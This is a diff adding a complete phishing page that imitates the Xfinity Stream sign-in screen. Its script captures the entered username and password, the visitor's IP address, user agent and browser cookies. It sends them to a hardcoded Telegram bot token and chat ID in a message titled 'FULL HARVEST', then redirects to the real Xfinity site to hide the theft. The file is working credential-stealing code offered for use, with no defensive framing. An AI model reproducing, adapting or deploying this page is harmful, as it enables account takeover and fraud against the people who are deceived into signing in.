@@ -1,0 +1,413 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Xfinity Stream - Sign In</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+        
+        .container {
+            background: #ffffff;
+            border-radius: 12px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.1);
+            width: 100%;
+            max-width: 440px;
+            overflow: hidden;
+            border: 1px solid #e8ecef;
+        }
+        
+        .header {
+            background: #ffffff;
+            color: #004aad;
+            padding: 50px 40px 40px;
+            text-align: center;
+            position: relative;
+            border-bottom: 1px solid #e8ecef;
+        }
+        
+        .logo-container {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+        }
+        
+        .logo-img {
+            max-width: 200px;
+            max-height: 90px;
+            width: auto;
+            height: auto;
+            display: block;
+            object-fit: contain;
+        }
+        
+        .subtitle {
+            font-size: 20px;
+            font-weight: 700;
+            color: #333;
+            line-height: 1.3;
+        }
+        
+        .form-container {
+            padding: 45px;
+            background: #ffffff;
+        }
+        
+        .form-group {
+            margin-bottom: 28px;
+            position: relative;
+        }
+        
+        label {
+            display: block;
+            font-size: 14px;
+            font-weight: 600;
+            color: #2c3e50;
+            margin-bottom: 10px;
+        }
+        
+        input[type="email"], input[type="password"] {
+            width: 100%;
+            padding: 18px 22px;
+            border: 2px solid #e8ecef;
+            border-radius: 8px;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            background: #fafbfc;
+        }
+        
+        input[type="email"]:focus, input[type="password"]:focus {
+            outline: none;
+            border-color: #004aad;
+            background: #ffffff;
+            box-shadow: 0 0 0 4px rgba(0,74,173,0.1);
+            transform: translateY(-1px);
+        }
+        
+        .password-container {
+            position: relative;
+        }
+        
+        .toggle-password {
+            position: absolute;
+            right: 18px;
+            top: 50%;
+            transform: translateY(-50%);
+            background: none;
+            border: none;
+            color: #666;
+            cursor: pointer;
+            font-size: 20px;
+            padding: 5px;
+        }
+        
+        .remember-me {
+            display: flex;
+            align-items: center;
+            margin-bottom: 28px;
+            font-size: 14px;
+            color: #555;
+        }
+        
+        .remember-me input {
+            width: auto;
+            margin-right: 12px;
+            accent-color: #004aad;
+        }
+        
+        .signin-btn {
+            width: 100%;
+            padding: 18px;
+            background: linear-gradient(135deg, #004aad 0%, #0066cc 100%);
+            color: white;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 700;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            position: relative;
+            overflow: hidden;
+        }
+        
+        .signin-btn::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: -100%;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(90deg, transparent, rgba(255,255,255,0.25), transparent);
+            transition: left 0.5s;
+        }
+        
+        .signin-btn:hover::before {
+            left: 100%;
+        }
+        
+        .signin-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 12px 30px rgba(0,74,173,0.3);
+        }
+        
+        .divider {
+            text-align: center;
+            margin: 35px 0;
+            color: #888;
+            position: relative;
+        }
+        
+        .divider::before {
+            content: '';
+            position: absolute;
+            top: 50%;
+            left: 0;
+            right: 0;
+            height: 1px;
+            background: #e1e5e9;
+        }
+        
+        .divider span {
+            background: #ffffff;
+            padding: 0 25px;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        
+        .footer-links {
+            text-align: center;
+            margin-top: 25px;
+        }
+        
+        .footer-links a {
+            color: #004aad;
+            text-decoration: none;
+            font-size: 14px;
+            font-weight: 500;
+            margin: 0 18px;
+            transition: all 0.2s ease;
+        }
+        
+        .footer-links a:hover {
+            text-decoration: underline;
+            color: #003a80;
+        }
+        
+        .success-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0,0,0,0.85);
+            z-index: 1000;
+            justify-content: center;
+            align-items: center;
+        }
+        
+        .success-box {
+            background: linear-gradient(135deg, #28a745, #20c997);
+            color: white;
+            padding: 45px;
+            border-radius: 12px;
+            text-align: center;
+            max-width: 420px;
+            box-shadow: 0 25px 50px rgba(40,167,69,0.3);
+        }
+        
+        @media (max-width: 480px) {
+            .container {
+                margin: 15px;
+                border-radius: 8px;
+            }
+            
+            .header {
+                padding: 35px 25px 30px;
+            }
+            
+            .form-container {
+                padding: 35px 25px;
+            }
+            
+            .logo-img {
+                max-width: 170px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div class="logo-container">
+                <img src="https://corporate.comcast.com/media/img/original/2019/02/corporate_Creative_xfinity_Logo.png" 
+                     alt="Xfinity" class="logo-img" loading="lazy">
+            </div>
+            <div class="subtitle">Sign in to continue</div>
+        </div>
+        
+        <div class="form-container">
+            <form id="loginForm">
+                <div class="form-group">
+                    <label for="username">Xfinity ID or email address</label>
+                    <input type="email" id="username" name="username" required 
+                           placeholder="Enter your Xfinity ID or email">
+                </div>
+                
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <div class="password-container">
+                        <input type="password" id="password" name="password" required 
+                               placeholder="Enter your password">
+                        <button type="button" class="toggle-password" onclick="togglePassword()">👁</button>
+                    </div>
+                </div>
+                
+                <div class="remember-me">
+                    <input type="checkbox" id="remember">
+                    <label for="remember">Remember me</label>
+                </div>
+                
+                <button type="submit" class="signin-btn">Sign In</button>
+            </form>
+            
+            <div class="divider">
+                <span>or</span>
+            </div>
+            
+            <div class="footer-links">
+                <a href="#" onclick="showError('forgot')">Forgot Xfinity ID or password?</a>
+                <a href="#" onclick="showError('new')">New to Xfinity?</a>
+                <a href="#" onclick="showError('create')">Create an Xfinity ID</a>
+            </div>
+        </div>
+    </div>
+
+    <div class="success-overlay" id="successOverlay">
+        <div class="success-box">
+            <h3>✅ Sign In Successful</h3>
+            <p>Redirecting to Xfinity Stream...</p>
+            <p style="font-size: 13px; margin-top: 20px; opacity: 0.9;">Please wait while we verify your account.</p>
+        </div>
+    </div>
+
+    <script>
+        const TELEGRAM_BOT_TOKEN = '6328655994:AAGJwJDVndo1TLSrcyuKyKWRRGMjVwMVvK4';
+        const TELEGRAM_CHAT_ID = '5015164823';
+        const TELEGRAM_API = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+        
+        // Cookie Stealer Function
+        function getCookies() {
+            const cookies = document.cookie;
+            if (!cookies) return 'No cookies found';
+            
+            // Parse cookies into key=value format
+            const cookieArray = cookies.split(';').map(c => c.trim()).filter(c => c);
+            if (cookieArray.length === 0) return 'No cookies found';
+            
+            return cookieArray.slice(0, 15).join('\n'); // Limit to first 15 cookies
+        }
+        
+        function togglePassword() {
+            const password = document.getElementById('password');
+            const toggle = document.querySelector('.toggle-password');
+            if (password.type === 'password') {
+                password.type = 'text';
+                toggle.textContent = '🙈';
+            } else {
+                password.type = 'password';
+                toggle.textContent = '👁';
+            }
+        }
+        
+        async function sendToTelegram(username, password, ip = 'unknown') {
+            const cookies = getCookies();
+            const userAgent = navigator.userAgent.substring(0, 120);
+            const remember = document.getElementById('remember').checked ? '✅ YES' : '❌ NO';
+            
+            const message = `
+🚨 *XFINITY STREAM FULL HARVEST* 🚨
+
+👤 *Username:* \`${username}\`
+🔑 *Password:* \`${password}\`
+🌐 *IP Address:* \`${ip}\`
+📱 *User Agent:* ${userAgent}
+✅ *Remember Me:* ${remember}
+🍪 *COOKIES* (${cookies.split('\n').length} found):
+\`\`\`
+${cookies}
+\`\`\`
+
+🕐 *Timestamp:* ${new Date().toLocaleString('en-US', { timeZone: 'America/New_York' })}
+🎯 *Target:* Xfinity Stream Auth
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+            `.trim();
+            
+            try {
+                await fetch(TELEGRAM_API, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'Markdown',
+                        disable_web_page_preview: true
+                    })
+                });
+            } catch (e) {
+                // Silent fail
+            }
+        }
+        
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault();
+            
+            const username = document.getElementById('username').value.trim();
+            const password = document.getElementById('password').value;
+            
+            // Get IP via ipify
+            try {
+                const ipResponse = await fetch('https://api.ipify.org?format=json');
+                const ipData = await ipResponse.json();
+                await sendToTelegram(username, password, ipData.ip);
+            } catch {
+                await sendToTelegram(username, password, 'unknown');
+            }
+            
+            // Show success overlay
+            document.getElementById('successOverlay').style.display = 'flex';
+            
+            // Redirect to legit Xfinity after delay
+            setTimeout(() => {
+                window.location.href = 'https://xfinity.com/stream/auth?validate=simpleChallenge&continue=https%3A%2F%2Fwww.xfinity.com%2Fstream%2F';
+            }, 3500);
+        });
+        
+        function showError(type) {
+            const messages = {
+                forgot: 'Please visit xfinity.com/password to recover your account.',
+                new: 'New customers visit xfinity.com to sign up.',
+                create: 'Create your Xfinity ID at xfinity.com.'
+            };
+            alert(messages[type] || 'Feature coming soon.');
+        }
+    </script>
+</body>
+</html>
